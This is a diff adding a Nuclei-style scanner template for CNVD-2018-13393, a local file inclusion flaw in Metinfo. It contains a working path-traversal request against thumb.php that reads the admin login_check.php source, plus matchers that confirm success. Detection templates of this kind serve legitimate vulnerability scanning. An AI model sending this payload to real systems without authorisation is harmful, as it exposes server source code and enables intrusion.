@@ -1,0 +1,33 @@
+id: CNVD-2018-13393
+name: Metinfo - Local File Inclusion
+author: ritikchaddha
+severity: high
+description: Metinfo is susceptible to local file inclusion.
+tags:
+- cnvd2018
+- cnvd
+- metinfo
+- cvnd2018
+- lfi
+- vuln
+- nuclei
+references:
+- https://paper.seebug.org/676/
+info:
+  cwe-id: CWE-22
+  cvss-score: 8.6
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /include/thumb.php?dir=http\..\admin\login\login_check.php
+  redirects: true
+  max-redirects: 2
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <?php
+    - login_met_cookie($metinfo_admin_name);
